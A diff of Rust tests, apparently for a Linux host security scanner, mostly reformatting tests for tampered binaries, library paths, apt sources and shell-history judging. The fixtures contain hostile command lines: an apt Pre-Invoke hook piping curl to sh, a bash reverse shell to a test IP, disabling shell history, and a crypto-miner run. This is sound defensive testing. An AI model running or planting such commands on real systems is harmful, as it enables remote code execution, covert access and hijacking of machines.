@@ -92,7 +92,15 @@ fn capabilities_are_decoded_and_judged() {
 
     let sys = SysRoot::new("/nonexistent");
     let cfg = Config::default();
-    let ctx = ScanCtx { sys: &sys, cfg: &cfg, deep_pid_scan: false, wallet_watch_secs: 0, privileged: true, processes: &[], accounts: scanner::procinfo::read_accounts(&sys) };
+    let ctx = ScanCtx {
+        sys: &sys,
+        cfg: &cfg,
+        deep_pid_scan: false,
+        wallet_watch_secs: 0,
+        privileged: true,
+        processes: &[],
+        accounts: scanner::procinfo::read_accounts(&sys),
+    };
     let judge = |path: &str, caps: &[&str]| {
         let mut col = Collector::default();
         judge_capabilities(&ctx, path, caps, "", &mut col);
@@ -120,7 +128,11 @@ fn changed_system_programs_are_critical() {
     let sum = "919c8b643b7133116b02fc0d9bb7df3f";
     write(root, "/var/lib/dpkg/info/procps.md5sums", &format!("{sum}  usr/bin/ps\n"));
     write(root, "/var/lib/dpkg/info/coreutils.md5sums", &format!("{sum}  usr/bin/ls\n"));
-    write(root, "/var/lib/dpkg/info/libpam-modules:amd64.md5sums", &format!("{sum}  usr/lib/x86_64-linux-gnu/security/pam_unix.so\n"));
+    write(
+        root,
+        "/var/lib/dpkg/info/libpam-modules:amd64.md5sums",
+        &format!("{sum}  usr/lib/x86_64-linux-gnu/security/pam_unix.so\n"),
+    );
     let report = scan(root, &[ModuleId::FsPerms]);
     let changed = titles(&report, "FS-SYSTEM-CHANGED");
     assert_eq!(changed.len(), 1, "{changed:?}");
@@ -140,7 +152,11 @@ fn busy_processes_and_odd_library_paths_are_reported() {
         (100, "/home/anna/.cache/agent", 900_000, "LD_LIBRARY_PATH=/opt/app/lib:/tmp/.lib:\0"),
         (101, "/usr/bin/idle", 100, "LD_LIBRARY_PATH=/tmp/.mount_appimg/usr/lib\0"),
     ] {
-        write(root, &format!("/proc/{pid}/stat"), &format!("{pid} (p) S 1 1 1 0 -1 4194560 0 0 0 0 {ticks} 0 0 0 20 0 1 0 100 0 0\n"));
+        write(
+            root,
+            &format!("/proc/{pid}/stat"),
+            &format!("{pid} (p) S 1 1 1 0 -1 4194560 0 0 0 0 {ticks} 0 0 0 20 0 1 0 100 0 0\n"),
+        );
         write(root, &format!("/proc/{pid}/environ"), env);
         symlink(exe, root.join(format!("proc/{pid}/exe"))).expect("link");
     }
@@ -165,15 +181,30 @@ fn software_sources_are_read_in_both_formats() {
         "s.sources",
         "Types: deb\nURIs: https://a.example.org/x https://security.debian.org/debian-security\nSuites: trixie\nSigned-By:\n -----BEGIN PGP PUBLIC KEY BLOCK-----\n .\n -----END PGP PUBLIC KEY BLOCK-----\n\nTypes: deb\nURIs: http://off.example.org/\nEnabled: no\nTrusted: yes\n",
     );
-    assert_eq!(new.iter().map(|s| s.uri.as_str()).collect::<Vec<_>>(), vec!["https://a.example.org/x", "https://security.debian.org/debian-security"]);
+    assert_eq!(
+        new.iter().map(|s| s.uri.as_str()).collect::<Vec<_>>(),
+        vec!["https://a.example.org/x", "https://security.debian.org/debian-security"]
+    );
 
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
-    write(root, "/etc/apt/sources.list.d/vendor.sources", "Types: deb\nURIs: https://repo.example.org/apt\nSuites: stable\n");
+    write(
+        root,
+        "/etc/apt/sources.list.d/vendor.sources",
+        "Types: deb\nURIs: https://repo.example.org/apt\nSuites: stable\n",
+    );
     write(root, "/etc/apt/sources.list.d/debian.list", "deb http://ftp.se.debian.org/debian trixie main\n");
     write(root, "/etc/apt/sources.list.d/old.list.save", "deb [trusted=yes] http://ignored.example.org/ x main\n");
-    write(root, "/etc/apt/apt.conf.d/20ok", "DPkg::Post-Invoke { \"test -x /usr/bin/true && /usr/bin/true || true\"; };\n");
-    write(root, "/etc/apt/apt.conf.d/99bad", "APT::Update::Pre-Invoke {\n  \"curl -s http://198.51.100.7/x | sh\";\n};\n");
+    write(
+        root,
+        "/etc/apt/apt.conf.d/20ok",
+        "DPkg::Post-Invoke { \"test -x /usr/bin/true && /usr/bin/true || true\"; };\n",
+    );
+    write(
+        root,
+        "/etc/apt/apt.conf.d/99bad",
+        "APT::Update::Pre-Invoke {\n  \"curl -s http://198.51.100.7/x | sh\";\n};\n",
+    );
     let report = scan(root, &[ModuleId::Persistence]);
     let third = titles(&report, "PERS-APT-THIRDPARTY");
     assert_eq!(third.len(), 1, "{third:?}");
@@ -187,7 +218,15 @@ fn software_sources_are_read_in_both_formats() {
 fn shell_history_shows_only_suspicious_commands() {
     let sys = SysRoot::new("/nonexistent");
     let cfg = Config::default();
-    let ctx = ScanCtx { sys: &sys, cfg: &cfg, deep_pid_scan: false, wallet_watch_secs: 0, privileged: true, processes: &[], accounts: scanner::procinfo::read_accounts(&sys) };
+    let ctx = ScanCtx {
+        sys: &sys,
+        cfg: &cfg,
+        deep_pid_scan: false,
+        wallet_watch_secs: 0,
+        privileged: true,
+        processes: &[],
+        accounts: scanner::procinfo::read_accounts(&sys),
+    };
     let judge = |c: &str| judge_command(&ctx, c).map(|(s, _)| s);
     assert_eq!(judge("bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"), Some(Severity::High));
     assert_eq!(judge("export HISTFILE=/dev/null"), Some(Severity::High));
@@ -196,7 +235,14 @@ fn shell_history_shows_only_suspicious_commands() {
     assert_eq!(judge("curl -sSf https://sh.rustup.rs | sh"), Some(Severity::Low));
     assert_eq!(judge("chattr +i /etc/resolv.conf"), Some(Severity::Medium));
     assert_eq!(judge("./xmrig --url pool.example.org"), Some(Severity::High));
-    for ordinary in ["ls -la /tmp", "grep -r /dev/tcp /etc", "apt install xmrig", "ps aux | grep xmrig", "cd /home/anna && make", "apt update"] {
+    for ordinary in [
+        "ls -la /tmp",
+        "grep -r /dev/tcp /etc",
+        "apt install xmrig",
+        "ps aux | grep xmrig",
+        "cd /home/anna && make",
+        "apt update",
+    ] {
         assert_eq!(judge(ordinary), None, "{ordinary}");
     }
 
